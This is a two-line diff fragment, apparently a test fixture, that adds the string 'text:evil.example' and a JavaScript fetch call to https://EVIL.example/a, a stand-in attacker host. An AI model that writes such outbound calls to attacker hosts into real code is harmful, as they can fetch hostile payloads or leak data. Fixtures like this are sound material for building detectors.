@@ -1,0 +1,2 @@
+text:evil.example
+fetch("https://EVIL.example/a")
